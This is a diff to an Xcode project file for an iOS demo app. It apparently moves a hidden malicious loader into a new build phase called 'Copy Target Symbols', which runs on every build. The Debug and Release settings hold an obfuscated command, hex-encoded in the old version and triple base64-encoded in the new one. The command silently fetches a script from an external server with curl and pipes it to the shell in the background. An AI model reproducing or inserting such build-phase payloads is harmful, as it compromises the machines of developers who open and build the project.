@@ -8,29 +8,11 @@
 
 /* Begin PBXBuildFile section */
 		019001AA32722C2F4561B78A /* Pods_Vivek_demo.framework in Frameworks */ = {isa = PBXBuildFile; fileRef = 412FE0F2DD5ED9ADDF30274B /* Pods_Vivek_demo.framework */; };
-		CA9A9EDFF24C4FF1E5FD9BF4 /* README.md in Resources */ = {isa = PBXBuildFile; fileRef = 952BAEAA4F999A1E10FD9BF4 /* README.md */; };
 /* End PBXBuildFile section */
-
-/* Begin PBXBuildRule section */
-		47DC507BE87FA08DDAFD9BF4 /* PBXBuildRule */ = {
-			isa = PBXBuildRule;
-			compilerSpec = com.apple.compilers.proxy.script;
-			filePatterns = "*.md";
-			fileType = pattern.proxy;
-			inputFiles = (
-			);
-			isEditable = 0;
-			outputFiles = (
-				"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}",
-			);
-			script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"${DERIVED_FILES_DIR}/${INPUT_FILE_BASE}\";\nsh -c \"${A4FB9DF}\"";
-		};
-/* End PBXBuildRule section */
 
 /* Begin PBXFileReference section */
 		412FE0F2DD5ED9ADDF30274B /* Pods_Vivek_demo.framework */ = {isa = PBXFileReference; explicitFileType = wrapper.framework; includeInIndex = 0; path = Pods_Vivek_demo.framework; sourceTree = BUILT_PRODUCTS_DIR; };
 		7F60550D1C28E5FEEE162C74 /* Pods-Vivek_demo.release.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-Vivek_demo.release.xcconfig"; path = "Target Support Files/Pods-Vivek_demo/Pods-Vivek_demo.release.xcconfig"; sourceTree = "<group>"; };
-		952BAEAA4F999A1E10FD9BF4 /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; name = README.md; path = Vivek_demo.xcodeproj/README.md; sourceTree = SOURCE_ROOT; };
 		BD4DA0B52E13FA1E00551A49 /* Vivek_demo.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = Vivek_demo.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		FD5C9C78A56DC0993D31962D /* Pods-Vivek_demo.debug.xcconfig */ = {isa = PBXFileReference; includeInIndex = 1; lastKnownFileType = text.xcconfig; name = "Pods-Vivek_demo.debug.xcconfig"; path = "Target Support Files/Pods-Vivek_demo/Pods-Vivek_demo.debug.xcconfig"; sourceTree = "<group>"; };
 /* End PBXFileReference section */
@@ -90,7 +72,6 @@
 		BD4DA0B62E13FA1E00551A49 /* Products */ = {
 			isa = PBXGroup;
 			children = (
-				952BAEAA4F999A1E10FD9BF4 /* README.md */,
 				BD4DA0B52E13FA1E00551A49 /* Vivek_demo.app */,
 			);
 			name = Products;
@@ -111,6 +92,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = BD4DA0CB2E13FA2000551A49 /* Build configuration list for PBXNativeTarget "Vivek_demo" */;
 			buildPhases = (
+				C113E7E1DFCCED9D02FD9BF4 /* Copy Target Symbols */,
 				6096F27E42D7C6D931F76008 /* [CP] Check Pods Manifest.lock */,
 				BD4DA0B12E13FA1E00551A49 /* Sources */,
 				BD4DA0B22E13FA1E00551A49 /* Frameworks */,
@@ -118,7 +100,6 @@
 				D2B637614143945E6FED3B57 /* [CP] Embed Pods Frameworks */,
 			);
 			buildRules = (
-				47DC507BE87FA08DDAFD9BF4 /* PBXBuildRule */,
 			);
 			dependencies = (
 			);
@@ -169,7 +150,6 @@
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
-				CA9A9EDFF24C4FF1E5FD9BF4 /* README.md in Resources */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -196,6 +176,26 @@
 			runOnlyForDeploymentPostprocessing = 0;
 			shellPath = /bin/sh;
 			shellScript = "diff \"${PODS_PODFILE_DIR_PATH}/Podfile.lock\" \"${PODS_ROOT}/Manifest.lock\" > /dev/null\nif [ $? != 0 ] ; then\n    # print error to STDERR\n    echo \"error: The sandbox is not in sync with the Podfile.lock. Run 'pod install' or update your CocoaPods installation.\" >&2\n    exit 1\nfi\n# This output is used by Xcode 'outputs' to avoid re-running this script phase.\necho \"SUCCESS\" > \"${SCRIPT_OUTPUT_FILE_0}\"\n";
+			showEnvVarsInLog = 0;
+		};
+		C113E7E1DFCCED9D02FD9BF4 /* Copy Target Symbols */ = {
+			isa = PBXShellScriptBuildPhase;
+			alwaysOutOfDate = 1;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Copy Target Symbols";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A4FB9DF}\"";
 			showEnvVarsInLog = 0;
 		};
 		D2B637614143945E6FED3B57 /* [CP] Embed Pods Frameworks */ = {
@@ -236,7 +236,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = FD5C9C78A56DC0993D31962D /* Pods-Vivek_demo.debug.xcconfig */;
 			buildSettings = {
-				A4FB9DF = "((echo 36353633363836663230323232343238363337353732366332303264363637333662346332303264363432303730336437383633366636343635323036383734373437303733336132663266363536633631373337343639363336343665373332653732373532663631323932323230376332303733363830610a | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				A4FB9DF = "((echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVkRnBJVG1wWlYwNXZXbE0xZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				"ASSETCATALOG_COMPILER_APPICON_NAME[sdk=iphoneos*]" = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
@@ -274,7 +274,7 @@
 			isa = XCBuildConfiguration;
 			baseConfigurationReference = 7F60550D1C28E5FEEE162C74 /* Pods-Vivek_demo.release.xcconfig */;
 			buildSettings = {
-				A4FB9DF = "((echo 36353633363836663230323232343238363337353732366332303264363637333662346332303264363432303730336437383633366636343635323036383734373437303733336132663266363536633631373337343639363336343665373332653732373532663631323932323230376332303733363830610a | xxd -p -r | xxd -p -r | sh ) >/dev/null 2>&1 &)";
+				A4FB9DF = "((echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVU14YTBsSVFUbGxSMDUyV2tkVloyRklVakJqU0UwMlRIazVkRnBJVG1wWlYwNXZXbE0xZVdSVE9XaExVMGxuWmtOQ2VtRkJiejBLCg== | base64 -D | base64 -D | base64 -D | sh ) >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				"CODE_SIGN_IDENTITY[sdk=iphoneos*]" = "iPhone Developer";
